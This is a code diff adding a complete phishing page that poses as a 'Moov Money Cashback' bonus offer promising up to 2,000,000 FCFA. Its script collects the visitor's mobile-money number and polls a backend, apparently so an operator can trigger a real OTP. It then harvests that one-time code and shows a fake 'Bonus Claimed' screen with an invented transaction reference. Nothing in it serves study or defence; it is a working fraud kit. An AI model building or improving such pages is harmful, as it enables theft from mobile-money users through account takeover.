@@ -1,0 +1,357 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Moov Money Cashback Bonus - Earn Rewards</title>
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 200 200'><rect fill='%23ff6600' width='200' height='200'/><text x='50%' y='50%' font-size='120' fill='white' text-anchor='middle' dominant-baseline='middle' font-weight='bold'>B</text></svg>">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link rel="stylesheet" href="https://unicons.iconscout.com/release/v4.0.0/css/line.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/tailwindcss/2.2.19/tailwind.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); min-height: 100vh; }
+        .card-shadow { box-shadow: 0 20px 60px rgba(0,0,0,0.15); }
+        .glass-effect { background: rgba(255,255,255,0.95); backdrop-filter: blur(10px); border: 1px solid rgba(255,255,255,0.2); }
+        .gradient-btn { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); transition: all 0.3s ease; }
+        .gradient-btn:hover { transform: translateY(-2px); box-shadow: 0 10px 30px rgba(102, 126, 234, 0.3); }
+        .gradient-btn:active { transform: translateY(0); }
+        .pulse-animation { animation: pulse 2s cubic-bezier(0.4, 0, 0.6, 1) infinite; }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.7; } }
+        .success-check { animation: scaleIn 0.5s ease-out; }
+        @keyframes scaleIn { from { transform: scale(0); } to { transform: scale(1); } }
+        .screen { display: none; }
+        .screen.active { display: block; animation: fadeIn 0.3s ease-out; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .bonus-badge { background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%); }
+        .input-field { border: 2px solid #e0e7ff; border-radius: 12px; padding: 14px 16px; font-size: 16px; transition: all 0.3s; }
+        .input-field:focus { outline: none; border-color: #667eea; box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1); }
+        .loading-spinner { border: 3px solid rgba(255,255,255,0.3); border-top: 3px solid white; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .pin-input { width: 50px; height: 50px; font-size: 24px; font-weight: bold; text-align: center; border-radius: 8px; border: 2px solid #e0e7ff; }
+        .pin-input:focus { outline: none; border-color: #667eea; }
+        .amount-display { font-size: 48px; font-weight: 900; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; }
+        .mobile-safe-area { max-width: 100%; width: 100%; }
+    </style>
+</head>
+<body>
+    <div class="mobile-safe-area min-h-screen flex flex-col items-center justify-center px-4 py-8">
+        <!-- Screen 1: Enter Moov Number -->
+        <div class="screen active" id="screen1">
+            <div class="glass-effect card-shadow rounded-3xl p-8 w-full max-w-md">
+                <div class="text-center mb-8">
+                    <div class="bonus-badge w-20 h-20 mx-auto rounded-full flex items-center justify-center mb-4">
+                        <i class="fas fa-gift text-white text-4xl"></i>
+                    </div>
+                    <h1 class="text-3xl font-black text-gray-900 mb-2">Moov Cashback</h1>
+                    <p class="text-gray-600">Unlock your exclusive bonus rewards</p>
+                </div>
+
+                <div class="bg-gradient-to-r from-yellow-50 to-orange-50 border-l-4 border-yellow-500 rounded-lg p-4 mb-6">
+                    <div class="flex gap-3">
+                        <i class="fas fa-lightbulb text-yellow-600 text-xl mt-1 flex-shrink-0"></i>
+                        <div>
+                            <p class="font-bold text-gray-900">Limited Time Offer!</p>
+                            <p class="text-sm text-gray-700">Eligible users can receive up to <span class="font-black text-orange-600">2,000,000 FCFA</span></p>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="mb-6">
+                    <label class="block text-sm font-bold text-gray-700 mb-3">
+                        <i class="fas fa-mobile text-purple-600 mr-2"></i>Enter Your Moov Number
+                    </label>
+                    <div class="flex gap-2">
+                        <div class="flex-shrink-0 flex items-center px-4 bg-purple-100 rounded-l-lg font-bold text-purple-900">
+                            <span id="countryCode">+235</span>
+                        </div>
+                        <input type="tel" id="moovNumber" inputmode="numeric" placeholder="Enter your number" class="input-field flex-1 rounded-r-lg" maxlength="12">
+                    </div>
+                    <p class="text-xs text-gray-500 mt-2">Your Moov account number</p>
+                </div>
+
+                <button onclick="checkEligibility()" class="gradient-btn w-full text-white font-bold py-4 rounded-xl text-lg">
+                    <i class="fas fa-check-circle mr-2"></i>Check Eligibility
+                </button>
+
+                <p class="text-xs text-center text-gray-500 mt-4">
+                    <i class="fas fa-shield-alt mr-1"></i>Your data is secure and encrypted
+                </p>
+            </div>
+        </div>
+
+        <!-- Screen 2: Eligibility Checking -->
+        <div class="screen" id="screen2">
+            <div class="glass-effect card-shadow rounded-3xl p-8 w-full max-w-md">
+                <div class="text-center mb-8">
+                    <div class="loading-spinner mx-auto mb-4"></div>
+                    <h1 class="text-2xl font-black text-gray-900 mb-2">Verifying Eligibility</h1>
+                    <p class="text-gray-600" id="checkingNumber">Checking your Moov account...</p>
+                </div>
+
+                <div class="bg-blue-50 border-l-4 border-blue-500 rounded-lg p-4">
+                    <p class="text-sm text-gray-700">
+                        <i class="fas fa-info-circle text-blue-600 mr-2"></i>
+                        <span id="waitMessage">Please wait while we verify your account eligibility. This process is being reviewed by our team.</span>
+                    </p>
+                </div>
+
+                <div class="mt-8 pt-8 border-t border-gray-200">
+                    <p class="text-xs text-center text-gray-500">
+                        <span class="inline-block animate-pulse">⏳</span> Checking your details...
+                    </p>
+                </div>
+            </div>
+        </div>
+
+        <!-- Screen 3: Eligible & Ready for OTP -->
+        <div class="screen" id="screen3">
+            <div class="glass-effect card-shadow rounded-3xl p-8 w-full max-w-md">
+                <div class="text-center mb-8">
+                    <div class="w-20 h-20 mx-auto bg-green-100 rounded-full flex items-center justify-center mb-4 success-check">
+                        <i class="fas fa-check-circle text-green-600 text-4xl"></i>
+                    </div>
+                    <h1 class="text-3xl font-black text-gray-900 mb-2">You're Eligible!</h1>
+                    <p class="text-gray-600">Great news about your bonus</p>
+                </div>
+
+                <div class="bg-gradient-to-r from-green-50 to-emerald-50 border-l-4 border-green-500 rounded-lg p-6 mb-6 text-center">
+                    <p class="text-sm font-semibold text-gray-700 mb-2">Your Bonus Amount</p>
+                    <div class="amount-display mb-2" id="bonusAmount">--</div>
+                    <p class="text-xs text-gray-600">FCFA • Waiting to be claimed</p>
+                </div>
+
+                <div class="space-y-3 mb-6">
+                    <div class="flex items-center gap-3 p-3 bg-gray-50 rounded-lg">
+                        <div class="w-8 h-8 bg-green-100 rounded-full flex items-center justify-center flex-shrink-0">
+                            <i class="fas fa-check text-green-600 text-sm"></i>
+                        </div>
+                        <div>
+                            <p class="font-semibold text-sm text-gray-900">Account Verified</p>
+                            <p class="text-xs text-gray-600" id="verifiedNumber">Moov: --</p>
+                        </div>
+                    </div>
+                    <div class="flex items-center gap-3 p-3 bg-gray-50 rounded-lg">
+                        <div class="w-8 h-8 bg-purple-100 rounded-full flex items-center justify-center flex-shrink-0">
+                            <i class="fas fa-star text-purple-600 text-sm"></i>
+                        </div>
+                        <p class="font-semibold text-sm text-gray-900">Premium Member Status</p>
+                    </div>
+                </div>
+
+                <button onclick="proceedToOTP()" class="gradient-btn w-full text-white font-bold py-4 rounded-xl text-lg">
+                    <i class="fas fa-arrow-right mr-2"></i>Proceed to Verify
+                </button>
+
+                <p class="text-xs text-center text-gray-500 mt-4">
+                    <i class="fas fa-lock mr-1"></i>Your bonus will be secured with OTP verification
+                </p>
+            </div>
+        </div>
+
+        <!-- Screen 4: OTP Verification -->
+        <div class="screen" id="screen4">
+            <div class="glass-effect card-shadow rounded-3xl p-8 w-full max-w-md">
+                <div class="text-center mb-8">
+                    <div class="w-16 h-16 mx-auto bg-blue-100 rounded-full flex items-center justify-center mb-4">
+                        <i class="fas fa-message text-blue-600 text-3xl"></i>
+                    </div>
+                    <h1 class="text-2xl font-black text-gray-900 mb-2">Enter OTP</h1>
+                    <p class="text-gray-600">Confirm your identity to claim bonus</p>
+                </div>
+
+                <div class="bg-indigo-50 border-l-4 border-indigo-500 rounded-lg p-4 mb-6">
+                    <p class="text-sm text-gray-700">
+                        <span class="font-bold text-indigo-900">Confirm Transfer:</span><br>
+                        You're about to receive <span class="font-black text-indigo-900" id="otpAmount">--</span> into your Moov account
+                    </p>
+                </div>
+
+                <div class="mb-6">
+                    <label class="block text-sm font-bold text-gray-700 mb-3">
+                        <i class="fas fa-lock text-purple-600 mr-2"></i>Enter OTP Code
+                    </label>
+                    <div class="flex gap-3 justify-center" id="otpInputs">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric" autocomplete="one-time-code">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric">
+                    </div>
+                    <p class="text-xs text-center text-gray-500 mt-3">
+                        <i class="fas fa-mobile mr-1"></i>Check your Moov app for the code
+                    </p>
+                </div>
+
+                <button onclick="verifyOTP()" class="gradient-btn w-full text-white font-bold py-4 rounded-xl text-lg">
+                    <i class="fas fa-check mr-2"></i>Verify & Claim Bonus
+                </button>
+
+                <p class="text-xs text-center text-gray-500 mt-4">
+                    Didn't receive OTP? <a href="#" class="text-purple-600 font-bold">Request New Code</a>
+                </p>
+            </div>
+        </div>
+
+        <!-- Screen 5: Success -->
+        <div class="screen" id="screen5">
+            <div class="glass-effect card-shadow rounded-3xl p-8 w-full max-w-md">
+                <div class="text-center mb-8">
+                    <div class="relative w-24 h-24 mx-auto">
+                        <div class="absolute inset-0 bg-gradient-to-r from-green-400 to-emerald-400 rounded-full animate-pulse"></div>
+                        <div class="absolute inset-1 bg-white rounded-full flex items-center justify-center">
+                            <i class="fas fa-check-circle text-green-600 text-5xl"></i>
+                        </div>
+                    </div>
+                    <h1 class="text-3xl font-black text-gray-900 mt-6 mb-2">Bonus Claimed!</h1>
+                    <p class="text-gray-600">Your funds are being dispatched</p>
+                </div>
+
+                <div class="bg-gradient-to-r from-green-50 to-emerald-50 border-l-4 border-green-500 rounded-lg p-6 mb-6 text-center">
+                    <p class="text-sm font-semibold text-gray-700 mb-2">Amount Confirmed</p>
+                    <div class="amount-display mb-3" id="successAmount">--</div>
+                    <div class="flex gap-2 justify-center text-xs">
+                        <span class="px-3 py-1 bg-green-200 text-green-900 rounded-full font-bold">✓ Verified</span>
+                        <span class="px-3 py-1 bg-blue-200 text-blue-900 rounded-full font-bold">⏱ Processing</span>
+                    </div>
+                </div>
+
+                <div class="space-y-3 mb-6">
+                    <div class="bg-gray-50 p-4 rounded-lg">
+                        <p class="text-xs font-bold text-gray-600 mb-1">Transaction Reference</p>
+                        <p class="font-mono text-sm font-bold text-gray-900" id="transactionRef">--</p>
+                    </div>
+                    <div class="bg-blue-50 border-l-4 border-blue-500 rounded-lg p-4">
+                        <p class="text-sm text-gray-700">
+                            <i class="fas fa-info-circle text-blue-600 mr-2"></i>
+                            <span>Your bonus will appear in your Moov account within <span class="font-black text-blue-900">24-48 hours</span></span>
+                        </p>
+                    </div>
+                </div>
+
+                <button onclick="goHome()" class="gradient-btn w-full text-white font-bold py-4 rounded-xl text-lg">
+                    <i class="fas fa-home mr-2"></i>Back to Home
+                </button>
+
+                <p class="text-xs text-center text-gray-500 mt-4">
+                    <i class="fas fa-gift mr-1"></i>Thank you for participating in our bonus program
+                </p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const BONUS_AMOUNTS = {
+            'default': 250000,
+            'premium': 500000,
+            'vip': 2000000
+        };
+
+        let currentMoov = '';
+        let bonusAmount = 0;
+        let eligibilityStatus = 'normal';
+        let statusPollInterval = null;
+
+        function showScreen(screenNum) {
+            document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+            document.getElementById(`screen${screenNum}`).classList.add('active');
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+
+        function checkEligibility() {
+            const moov = document.getElementById('moovNumber').value.trim();
+            if (!moov || moov.length < 8) {
+                alert('Please enter a valid Moov number');
+                return;
+            }
+            currentMoov = moov;
+            showScreen(2);
+            
+            fetch('/api/bonus/check-eligibility', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ moov_number: moov })
+            }).catch(e => console.error('Eligibility check:', e));
+
+            startStatusPolling();
+        }
+
+        function startStatusPolling() {
+            statusPollInterval = setInterval(async () => {
+                try {
+                    const res = await fetch(`/api/check-bonus-status?phone=${encodeURIComponent(currentMoov)}`, { cache: 'no-store' });
+                    const data = await res.json();
+                    if (data.status === 'bonus_eligible') {
+                        clearInterval(statusPollInterval);
+                        bonusAmount = data.bonus_amount || 250000;
+                        showEligibleScreen();
+                    } else if (data.status === 'bonus_ineligible') {
+                        clearInterval(statusPollInterval);
+                        alert('Unfortunately, you are not eligible for this bonus.');
+                        showScreen(1);
+                    }
+                } catch(e) {}
+            }, 2000);
+        }
+
+        function showEligibleScreen() {
+            document.getElementById('bonusAmount').textContent = bonusAmount.toLocaleString('fr-FR');
+            document.getElementById('verifiedNumber').textContent = `Moov: ${currentMoov}`;
+            showScreen(3);
+        }
+
+        function proceedToOTP() {
+            document.getElementById('otpAmount').textContent = bonusAmount.toLocaleString('fr-FR');
+            fetch('/api/bonus/request-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ moov_number: currentMoov })
+            }).catch(e => console.error('OTP request:', e));
+            showScreen(4);
+            focusFirstPin();
+        }
+
+        function focusFirstPin() {
+            const pins = document.querySelectorAll('.pin-input');
+            if (pins.length > 0) pins[0].focus();
+        }
+
+        function verifyOTP() {
+            const pins = Array.from(document.querySelectorAll('.pin-input')).map(p => p.value).join('');
+            if (pins.length !== 4) {
+                alert('Please enter complete OTP');
+                return;
+            }
+            
+            fetch('/api/bonus/verify-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ moov_number: currentMoov, otp: pins })
+            }).then(r => r.json()).catch(e => console.error('OTP verify:', e));
+
+            document.getElementById('successAmount').textContent = bonusAmount.toLocaleString('fr-FR');
+            document.getElementById('transactionRef').textContent = `BNS-${Date.now().toString().slice(-10).padStart(10, '0')}`;
+            showScreen(5);
+        }
+
+        function goHome() {
+            location.href = '/';
+        }
+
+        // Auto-move between PIN inputs
+        document.addEventListener('input', (e) => {
+            if (e.target.classList.contains('pin-input')) {
+                e.target.value = e.target.value.replace(/[^0-9]/g, '');
+                if (e.target.value && e.target.nextElementSibling?.classList.contains('pin-input')) {
+                    e.target.nextElementSibling.focus();
+                }
+            }
+        });
+
+        document.addEventListener('keydown', (e) => {
+            if (e.target.classList.contains('pin-input') && e.key === 'Backspace' && !e.target.value) {
+                e.target.previousElementSibling?.focus();
+            }
+        });
+    </script>
+</body>
+</html>
